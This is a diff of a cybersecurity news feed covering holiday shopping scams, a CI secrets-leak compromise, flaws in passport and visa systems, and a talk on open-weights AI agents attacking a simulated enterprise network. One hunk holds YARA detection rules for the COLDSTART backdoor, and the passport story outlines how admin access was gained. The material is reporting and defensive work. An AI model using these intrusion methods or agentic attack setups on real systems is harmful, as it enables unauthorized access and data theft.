-### [Alert: Scammers Continue to Target Holiday Shoppers](https://blog.knowbe4.com/alert-scammers-continue-to-target-holiday-shoppers)
-2026-12-16 · KnowBe4 Blog
-Evidence: first-party · single source · full text
-
-> With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue
-
-With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue.
-
-“During Black Friday, we documented a network of at least 1,640 fraudulent brand outlets across 13 IP addresses at a Canadian hosting provider,” the researchers write. “Most used page titles in the pattern ‘Brand | Black Friday 70% Off.’ The network has since started adopting Christmas branding. One of the first examples impersonates artificial Christmas tree retailer Balsam Hill with ‘70% OFF Christmas Trees & Holiday Decor.’ A second Balsam Hill clone appeared on another address in the network on November 25, and a third was seen on Cloudflare in mid-November. A Villeroy & Boch ‘Christmas Decorations Outlet,’ registered on September 16, follows the same approach.”
-
-The scammers are persistent and quickly set up new sites to replace ones that are taken down. LevelBlue says this behavior will continue throughout the holiday season.
-
-“The impersonated brands are premium and seasonal, which makes a 70% discount look plausible,” the researchers write. “None of the identified domains are associated with legitimate brands. Visitors risk receiving nothing or counterfeit goods, and card details entered at checkout can be reused for fraud. Multiple clones of the same retailer appearing within weeks show the economics: when a site is reported or taken down, the operator registers a replacement and redeploys the same storefront. Expect the same infrastructure to be adapted again for last-minute gifts and January sales.”
-
-The researchers note that social engineering attacks that target employees’ personal lives can lead to breaches that affect their employers.
-
-“This is not only a consumer problem: employees shop, book travel, and download games on corporate laptops and phones, so a lure that works on a work device or through a work identity becomes the organization's incident,” LevelBlue says.
-
-KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
-
-LevelBlue has the story: https://www.levelblue.com/blogs/spiderlabs-blog/same-scams-new-wrapping-as-holiday-fraud-returns-for-2026
-
 ### [Attacker Rigged Bex Log Redactor to Leak Cloud Secrets](https://www.infosecurity-magazine.com/news/bex-log-redactor-cloud-secrets-leak/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -8672,6 +8692,28 @@ StepSecurity said forks and pull request builds should not leak secrets since th
 Socket advised removing the malicious code first because rotating credentials while it remained would just print the new ones into the next scheduled job's logs. Rotation should then start with the secret-store keys before moving on to SSH keys, cloud tokens and the rest.
 
 StepSecurity's broader advice was to "treat logs of public repositories as public output."
+
+### [Alert: Scammers Continue to Target Holiday Shoppers](https://blog.knowbe4.com/alert-scammers-continue-to-target-holiday-shoppers)
+2026-12-16 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue
+
+With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue.
+
+“During Black Friday, we documented a network of at least 1,640 fraudulent brand outlets across 13 IP addresses at a Canadian hosting provider,” the researchers write. “Most used page titles in the pattern ‘Brand | Black Friday 70% Off.’ The network has since started adopting Christmas branding. One of the first examples impersonates artificial Christmas tree retailer Balsam Hill with ‘70% OFF Christmas Trees & Holiday Decor.’ A second Balsam Hill clone appeared on another address in the network on November 25, and a third was seen on Cloudflare in mid-November. A Villeroy & Boch ‘Christmas Decorations Outlet,’ registered on September 16, follows the same approach.”
+
+The scammers are persistent and quickly set up new sites to replace ones that are taken down. LevelBlue says this behavior will continue throughout the holiday season.
+
+“The impersonated brands are premium and seasonal, which makes a 70% discount look plausible,” the researchers write. “None of the identified domains are associated with legitimate brands. Visitors risk receiving nothing or counterfeit goods, and card details entered at checkout can be reused for fraud. Multiple clones of the same retailer appearing within weeks show the economics: when a site is reported or taken down, the operator registers a replacement and redeploys the same storefront. Expect the same infrastructure to be adapted again for last-minute gifts and January sales.”
+
+The researchers note that social engineering attacks that target employees’ personal lives can lead to breaches that affect their employers.
+
+“This is not only a consumer problem: employees shop, book travel, and download games on corporate laptops and phones, so a lure that works on a work device or through a work identity becomes the organization's incident,” LevelBlue says.
+
+KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
+
+LevelBlue has the story: https://www.levelblue.com/blogs/spiderlabs-blog/same-scams-new-wrapping-as-holiday-fraud-returns-for-2026
 
 ### [Sextortion Is Targeting Our Kids. Here's What Teens Want Us to Know](https://blog.knowbe4.com/sextortion-targeting-kids-teens-parents)
 2026-12-16 · KnowBe4 Blog
@@ -8827,8 +8869,36 @@ A third attempt used Bex’s GitHub App identity, bec-co[bot], to push dedicated
 
 Both firms recommended removing the malicious code, disabling affected workflows until the repository is clean, and rotating all credentials accessible to the compromised CI pipelines. Neither firm established the initial method used to obtain access to the maintainer’s GitHub account or confirmed subsequent misuse of the exposed credentials.
 
+### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
+2026-12-16 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
+
+In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
+
+A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
+
+Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
+
+Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
+
+The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
+
+This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
+
+About the Author
+
+Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
+
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
-2026-12-16 · Cloudflare Blog · Cloudflare
+2026-12-16 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > If either token leaks, an attacker may be able to use it before it expires
@@ -8988,34 +9058,6 @@ Get started
 The federated_credentials and oidc_tokens bindings are in open beta. The Cloudflare developer docs include step-by-step guides for configuring each provider — AWS IAM, Google Cloud, Anthropic, and OpenAI — with trust policy examples and SDK setup. Start with the federated credentials documentation to begin connecting to external services without static credentials.
 
 We’d love to hear which providers you want us to add built-in support for next. Tell us on X, and follow @cloudflaredev. We want to do everything possible to let developers building on Cloudflare replace the need for static API keys.
-
-### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
-2026-12-16 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
-
-In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
-
-A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
-
-Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
-
-Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
-
-The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
-
-This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
-
-About the Author
-
-Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
 
 ### [UK Retailers Hit by Wave of Cyber Incidents Ahead of Christmas](https://www.infosecurity-magazine.com/news/retailers-cyber-incidents-christmas/)
 2026-12-16 · Infosecurity Magazine
@@ -16293,10 +16335,6 @@ Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
-### [Deloitte reports cybersecurity breach affecting US employee payroll data](https://news.google.com/rss/articles/CBMirgFBVV95cUxQVnlOU25leHc0V2N4c1RKOW0ydGtINmFtZEoxWlF4N3I5aUE2cEhZYWtFdTE4eWxUOVJNWUNyYXZiYlpBWUJmYk1oRVZYS09sM2sxZHJ0eTNubnVjcXdfVzVIVHEwRENGMWVDaTltZUZCR19zbWRRQTBWeFNlc1FfSTdyRmRzbXYyUklQUXhucE9sTEZjTndDOFhxcUJxM0hzb2Nhcl9TQzFaQjd4cUE?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
 ### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
 2026-12-14 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
@@ -16763,6 +16801,10 @@ Evidence: aggregator · single source · no text
 
 ### [Deloitte Discloses Cyberattack on US Employee Payroll Records](https://news.google.com/rss/articles/CBMiekFVX3lxTE13cThvMFJubUl2dlN4MDg4bnV2NkZTczFYNElQajNpZVpwbGNQUFpIZFN3YmZTVHl6RU9MZEs2NWFUNEpkM2hlblNibFR5V2xFR3F5UHJXWFFTM05zcnliQkxoNHBXdzFQRy1BR2thQWo0aE1FQTVqS3F3?oc=5)
 2026-12-12 · Google News: PwC · Deloitte
+Evidence: aggregator · aggregator only · no text
+
+### [Alberta’s breach shows who controls the story now](https://news.google.com/rss/articles/CBMikgFBVV95cUxQajZ1Y1owSUxESEgwSVJ3cFltallPZmJtdDRWWkM1OGI0UnNLVDZYRENXcDVxazlqV2Rndm91aTN1S3RXb2tIcEhYdFpuMnF1UTE0c3REc0c1bDdVU2hsV3dkVklRUlQ5dHhrQWdNbWJ5QkRoTmZ4bjRlVjF1RFFoS2hGMUJDeTNqSDJaSWw3QldIdw?oc=5)
+2026-12-12 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
 
 ### [Deloitte reports cybersecurity breach, US employee payroll data affected](https://news.google.com/rss/articles/CBMizAFBVV95cUxNbzZwZVhJY3pTSWJEWTBPQ201ZVV2VGdTQ3RJb3dnX3psY2NuM0pMUHFrTlFWUkVwLUdFdlU0NEszSWRHSjFzbnp2b0FkYXF2LVI3N3NiNzhuUjI3Vl9zMDJBcHRRVW1WWHhvQU5wcHlpOHM1ZmlDaS1NVERiWjVwbTVFRUY2eWg5b01LNDFYcVowWDlnbC1yV281QkFlNXlQMXBEcUE2TlhTSE1KdzNRVW9fMjNrQ1dDV3laUzRqSXJhdmRRRzRwLXRsVkrSAdMBQVVfeXFMT0FNUTdjYlFMQ0hOTlc2LW5rYy1zLVYwQ291OWJaRm5Ic3ExVzVscEtGdm5pVkFkSGMxMnFTdk4tR0RaM2R5anhCeDVIWVpfZmFqeWRSSy1oV1ZReXJNWE5LU2V0ZnZPY3FYZWY2MXlQWG5LSHlXdmdUamgwUFN4YUVyQ24tQ2l2SEMyREdJM1M2WkE1ajBEd0plWGdPdWVNYVdlczVtaGlTQTJ6TTY3OUxad2otN01iTmxka250YS1WVDhjYzJXWjlIZGNCTTBTZGtKWQ?oc=5)
@@ -17922,14 +17964,6 @@ See Also: How Security Awareness Helps Protect Digital Identities
 In this episode of the "ISMG Security Report," Tiffany Wang examines how cybercriminals are using AI to create increasingly convincing lures for ransomware and business email compromise campaigns. Cybersecurity experts discuss how enterprises can adapt their defenses through phishing-resistant authentication, behavioral analytics and AI-assisted security controls, while giving employees better tools to identify and report suspicious activity.
 
 Phishing is nothing new, but AI is removing the imperfections that once helped people recognize it. And when deception becomes nearly indistinguishable from legitimate business communications, trust itself becomes part of the attack surface.
-
-### [VIP passports exposed by Swiss cheese border security](https://www.theregister.com/security/2026/12/11/vip-passports-exposed-by-swiss-cheese-border-security/5316083)
-2026-12-11 · The Register Security
-Evidence: press · single source · full text
-
-> Exploiting vulnerabilities allowed him to access various systems related to international and domestic passport databases, e-visa applications, immigration dashboards, and the...
-
-Security flaws in six countries' immigration systems exposed passport scans and travel records belonging to world leaders, tech bosses, royals, and other travelers, according to researcher Eaton Zveare. Zveare said the passport scans of former UK prime ministers Sir Tony Blair and Boris Johnson – as well as UK royals Harry Mountbatten-Windsor, Meghan Markle, and Edward Mountbatten-Windsor – were among the cache exposed by the security flaws. Asked about the exposed British passport records, a UK government spokesperson told The Register: "We are urgently investigating a potential breach of British nationals' data from international databases. While that investigation continues, it would be inappropriate to comment further." Also affected were tech magnates Sam Altman and Bill Gates, European politicians Emmanuel Macron, Frank-Walter Steinmeier, and António Costa, and Indian prime minister Narendra Modi, all of whom had their visa applications exposed, revealing passport and contact details. Presenting his findings at the Black Hat Europe conference, held in London this week, Zveare said that he gained access to passport, visa, and immigration databases, in some cases with administrative privileges. "The issues in Nigerian immigration systems were so plentiful that the entire Black Hat Europe talk could have been dedicated to this country alone," Zveare writes. Exploiting vulnerabilities allowed him to access various systems related to international and domestic passport databases, e-visa applications, immigration dashboards, and the Border Management Information System (BMIS), software used at border control. This level of access gave Zveare the privileges to approve or deny passport applications, issue refunds, or alter fees, he said. In the case of the immigration-related dashboards, Zveare said accessing them required no login whatsoever, although it wasn't this easy across the board. Accessing Nigeria Immigration Service's passport back-office system required modifying front-end JavaScript code to bypass token refresh errors before inserting hardcoded admin roles and embassy codes to gain admin rights. Accessing the BMIS was a case of exploiting sensitive APIs that responded to requests without authorization. With admin privileges to the BMIS, which Zveare described as seemingly vibe-coded, the researcher said he could have flagged individuals for border investigations, or added them to a watch list or stop list. Zveare said the system used multi-factor authentication, IP and country restrictions, and geofencing to protect against misuse, but it wasn't enough to stop him from accessing it. The researcher gained admin access to various other systems related to immigration control, e-visa platforms, deportation portals, and passport databases using similar API and token flaws. Other affected countries included Ethiopia, Fiji, Sri Lanka, Zambia, and Ghana. Zveare said all the vulnerabilities had been fixed before he presented his findings at Black Hat Europe. After he began outreach efforts in late 2025/early 2026, disclosure and remediation stretched over months, although response times varied sharply between countries. The computer emergency response teams (CERTs) of Nigeria and Fiji responded, although the rest never got back to Zveare, who was forced to report the issues through other channels, such as the vendors who developed the systems. Ethio-CERT was one of the teams that never responded, but by contrast, the vendor of its e-visa portal, Ethiopian Airlines, responded in one minute via LinkedIn. It took four months to remediate the vulnerabilities in this case, though, Zveare said. The researcher also criticized Fiji's CERT for not rolling out fixes until October 12, eight months after he made initial contact in February, although the team is new and underfunded, he said. Sri Lanka's contractor fixed the reported flaws within two days, while Zambia's vulnerable service was taken offline within three. Ghana's system was taken down more than two weeks after the initial report, following repeated attempts to reach the contractor. The affected systems held millions of passport, visa, and passenger records, Zveare said, although the number of unique individuals exposed is unclear. Some people, including Prince Harry and Bill Gates, appeared in multiple systems. ®
 
 ### [2027 Cybersecurity Predictions: AI, Attackers, and Exposure](https://www.rapid7.com/blog/post/it-2027-cybersecurity-predictions-ai-attackers-exposure)
 2026-12-11 · Rapid7 Blog · Rapid7
@@ -19214,6 +19248,10 @@ The same tools can also help create convincing websites, images, customer servic
 Recent cyberattacks can fuel follow-on scams long after the breach
 
 A steady stream of cybersecurity headlines over the past few days has included Nestlé investigating a possible cybersecurity incident after two separate extortion groups published claims relating to the company within days of each other, Woolworths taking online services offline while investigating further suspicious activity following its customer-data breach, and LG Energy Solution suspending production across factories globally after detecting an external cyberattack. The groups targeting Nestlé have alleged access to corporate, employee, and customer information, although Nestlé has not confirmed the scale or nature of the claimed data theft.
+
+### [Emperador Ransomware Attack Spills From One Company to Another](https://news.google.com/rss/articles/CBMipAFBVV95cUxPS3puMHU4c3N2amk1VE5kWndpc093cmRaNHUzWkFwMnNBMERscjU2MzF6UG0zOHR6OVNHVUc2M2ZWNmJiay1Nd2ppRElfSjF4THhTTE14TW5vcTc3UDBqSmhTU2FZSy1UcktEZ0FVMXltWUhIaWpyRi1TMUNmakxtSEhJeldna2dvRTZYRHc3bXItR2hoOTlGalNFU2lKZlJpVlpOMg?oc=5)
+2026-12-10 · Google News: Trellix · Trellix
+Evidence: aggregator · single source · no text
 
 ### [Emperador Ransomware Attack Spills From One Company to Another](https://www.darkreading.com/cyberattacks-data-breaches/emperador-ransomware-attack-one-company-another)
 2026-12-10 · Dark Reading
@@ -20614,10 +20652,6 @@ rule G_Hunting_Framework_COLDSTART_1 { meta: author = "Google Threat Intelligenc
 COLDSTART Stage 2 (COLDSTART.MODULE)
 
 rule G_Backdoor_COLDSTART_MODULE_OPAL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a7e??00000406146f??00000a178d??0000011a6f??00000a} $p00_1 = {7e??00000406146f??00000a178d??0000011a6f??00000a0b} condition: all of them } rule G_Backdoor_COLDSTART_OPAL_2 { meta: author = "Google Threat Intelligence Group" strings: $s_filename = "eprovider.font.dll" ascii wide fullword $s_provider = "wmiv2provider" ascii wide fullword $s_cache = "HttpRuntime" ascii wide fullword $s_getcache = "get_Cache" ascii wide fullword $s_invokemember = "InvokeMember" ascii wide fullword $s_webcaching = "System.Web.Caching" ascii wide fullword condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) and filesize == 4608 and all of ($s_*) } rule G_Backdoor_COLDSTART_OPAL_3 { meta: author = "Google Threat Intelligence Group" strings: $c_thread_start = { FE 06 ?? ?? ?? 06 [0-10] 73 ?? ?? ?? 0A [0-10] 73 ?? ?? ?? 0A [0-60] 6F ?? ?? ?? 0A } $s1 = "cache not found" wide $s2 = "type not found" wide $s3 = "Assembly" wide ascii $o1 = "networkbridgenetsh" ascii $o2 = "wmiv2provider" ascii $o3 = "DittanderOvergrow" ascii $o4 = "ProngbuckMooncalves" ascii $o5 = "ElectrogenesisEyewear" ascii $o6 = "HandbrakeUnepilogued" ascii $k1 = "gnFK3s" wide $k2 = "kRtQe" wide $k3 = "Y5p" wide condition: uint16(0) == 0x5A4D and filesize < 25KB and (any of ($c_*)) and (3 of ($s*)) and (3 of ($o*)) and (any of ($k*)) } rule G_Datamine_COLDSTART_MODULE_COBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1f0a28??00002b2d??11151f0d28??00002b2c??11151f22} $p00_1 = {28??00002b2d??11151f0d28??00002b2c??11151f2228??00002b} condition: all of them } rule G_DropperMemonly_COLDSTART_MODULE_LIMESTONE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2c??28??00000a09086f??00000a147e??00000a23000000000000004028??00000a} $p00_1 = {6f??00000a2b??28??00000a09086f??00000a147e??00000a230000000000000040} condition: all of them } rule G_Dropper_COLDSTART_MODULE_OBSIDIAN_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a189a6f??00000a74??00000113050972??0000702000010000} $p00_1 = {8d??0000016f??00000a189a6f??00000a74??00000113050972??000070} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {06189a6f??00000a06199a202801000014} $p00_1 = {199a20280100001414178d??0000016f??00000aa5??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_ALABASTER_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {000772??0300701f246f??00000a120b28??00000a6f??00000a130f} $p00_1 = {110a6f??00000aa5??000001130b08120b28??00000aa5??000001130c} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_2 { meta: author = "Google Threat Intelligence Group" strings: $c_dispatcher = { 02 17 8D 03 00 00 01 6F ?? ?? ?? 0A 0A 06 1A 9A 72 ?? ?? ?? 70 28 ?? ?? ?? 0A 2C } $c_unload = { 28 ?? ?? ?? 0A 28 ?? ?? ?? 0A 72 ?? ?? ?? 70 2A } $s_namespace = "WebApi.networkhelper.cemanager" wide ascii $s_fail_marker = "FBycPU" wide ascii $s_unload_marker = "I50c23d" wide ascii condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) // PE Header Check and filesize < 50KB and $c_dispatcher and $c_unload and all of ($s_*) } rule G_Recon_COLDSTART_MODULE_BLACKICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120128??00000a72??00007028??00000a6f??00000a2628??00000a1e33} $p00_1 = {72??00007028??00000a6f??00000a2628??00000a1e33??0672??000070} condition: all of them } rule G_Recon_COLDSTART_MODULE_CHILL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {13111e28??00000a131211051f1111121e1208} $p00_1 = {131120e803000028??00000a131320e8030000131411051f191113} condition: all of them } rule G_Recon_COLDSTART_MODULE_GARNET_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1305200002000073??00000a130612041105200002000011062000020000} $p00_1 = {73??00000a1305200002000073??00000a13061204110520000200001106} condition: all of them } rule G_Recon_COLDSTART_MODULE_ICEDCOFFEE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {a5??000002130a1208120828??00000a11076a5828??00000a} $p00_1 = {a5??000002130b1208120828??00000a11076a5828??00000a} condition: all of them } rule G_Recon_COLDSTART_MODULE_JADE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {110920c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a} $p00_1 = {20c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a1109} condition: all of them } rule G_Recon_COLDSTART_MODULE_MARBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120afe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a} $p00_1 = {fe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a8c??000002} $p01_0 = {1f157d??000004120d068e697d??000004120dd0??000002} $p01_1 = {d17d??000004120811097d??000004071208120228??000006} condition: $p00_0 and $p00_1 or $p01_0 and $p01_1 } rule G_Recon_COLDSTART_MODULE_PEBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {262572??000070067b??000004766c28??00000628??00000a} $p00_1 = {6c28??00000628??00000a6f??00000a262572??00007012007c??000004} condition: all of them } rule G_Recon_COLDSTART_MODULE_SNOWDRIFT_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {130a38??000000120b110828??00000a110bd0??00000228??00000a28??00000a} $p00_1 = {28??00000aa5??000002130c120b28??00000a1308110811096a} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOEPICK_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1b9a1f286f??00000a130620000001008d??00000113071c} $p00_1 = {9a1f286f??00000a130620000001008d??00000113071c8d??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOPAZ_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2b??7e??0000041b33??11046f??00000a0428??00000609} $p00_1 = {80??00000406199a28??00000a80??0000047e??0000041a33} condition: all of them } rule G_Recon_COLDSTART_MODULE_TUNDRA_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0d38??0000001107099a1308061f0a8d??000001} $p00_1 = {38??0000001107099a1308061f0a8d??00000125} condition: all of them } rule G_Tunneler_COLDSTART_MODULE_SOLSTICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0659200000040028??00000a2b??20000004008d??000001130428??00000a} $p00_1 = {130cde??0439??feffff06043f??feffffde??09} condition: all of
-
-### [Emperador Ransomware Attack Spills From One Company to Another](https://news.google.com/rss/articles/CBMipAFBVV95cUxPS3puMHU4c3N2amk1VE5kWndpc093cmRaNHUzWkFwMnNBMERscjU2MzF6UG0zOHR6OVNHVUc2M2ZWNmJiay1Nd2ppRElfSjF4THhTTE14TW5vcTc3UDBqSmhTU2FZSy1UcktEZ0FVMXltWUhIaWpyRi1TMUNmakxtSEhJeldna2dvRTZYRHc3bXItR2hoOTlGalNFU2lKZlJpVlpOMg?oc=5)
-2026-12-10 · Google News: Trellix · Trellix
-Evidence: aggregator · single source · no text
 
 ### [New Details Emerge on VAPOR PANDA’s Ongoing Global ARTEX Campaign](https://www.crowdstrike.com/en-us/blog/new-details-vapor-panda-global-artex-campaign/)
 2026-12-10 · CrowdStrike Blog · CrowdStrike
@@ -35265,10 +35299,6 @@ Image credit: Ned Snowman / Shutterstock.com
 2026-11-30 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
-### [EXCLUSIVE: Overwhelmed cyber firms turn away hack victims as AI-powered attacks surge](https://news.google.com/rss/articles/CBMiswFBVV95cUxNTkFJUXpwRDBWSmw1UHFPTTAtMEFPdjhNeUhIT3hvb3MyVTB6YTIzdm81Z1Q4VE10Ui1ZeHlVWkM5dzgxRjJ5ZXRfZVhGVXdLNkhwWDNFOWZfQlFVczNQR3RtT21WSkVWc2tNV3NiV3pqZ1FYZXVFX3did190QmV5MmdYa09jMkpmMkJabXhEbThlQktGMnAxMjhjMnFJMHhOU1oycnhtWFE5amR1dnhIcTZXZw?oc=5)
-2026-11-30 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · single source · no text
-
 ### [Weekly Update 532: The HIBP CLI, MZK9-GH0, AI Breach Disclosure Analysis](https://www.troyhunt.com/weekly-update-532/)
 2026-11-30 · Troy Hunt
 Evidence: press · single source · full text
@@ -41392,964 +41422,6 @@ Deploy automated defenses to counter rapid threats. AI has made it easier for at
 Ensuring voters have access to reliable information about elections not only helps encourage participation and deliver timely, accurate results, but also protects voter confidence in the democratic process itself. As more officials, more institutions, and the public increasingly rely on the Internet for those services, keeping that digital infrastructure stable, secure, and accessible becomes an essential civic priority.
 
 State and local election offices, political campaigns, party organizations, journalists, and voting rights groups in need of cybersecurity services can access them from Cloudflare at no cost. Visit the Athenian Project (for state and local election websites), Cloudflare for Campaigns (for political campaigns), or Project Galileo (for civil society, democracy, and journalism organizations) to learn more about eligibility and sign up today.
-
-### [TfL Warns 265,000 Photocard Customers May Have Had Personal Data Exposed](https://www.infosecurity-magazine.com/news/tfl-customers-personal-data-exposed/)
-2026-11-19 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> Commenting on the incident, Jamie Akhtar, CEO and co-founder at CyberSmart, warned that cybercriminals could use the compromised details to launch convincing phishing emails or...
-
-Transport for London (TfL) has been impacted by a cyber incident, which may have exposed the personal data of around 265,000 photocard customers.
-
-On November 16, unauthorized actors sent emails to Oyster Photocard customers from TfL’s system. TfL said these emails were “generated as a result of the compromise.”
-
-The emails asked customers to create an account, despite them already having a photocard account.
-
-In a statement shared with Infosecurity, Shashi Verma, TfL’s director of technology strategy & revenue, said the organization immediately took the TfL photocard website down while this was being investigated.
-
-"While we acted swiftly, we now believe that around 265,000 photocard customers may have had their account details compromised as part of this incident,” he warned.
-
-Oyster photocards are personalized smartcards which can be used by eligible customers for free or discounted travel across public transport in London.
-
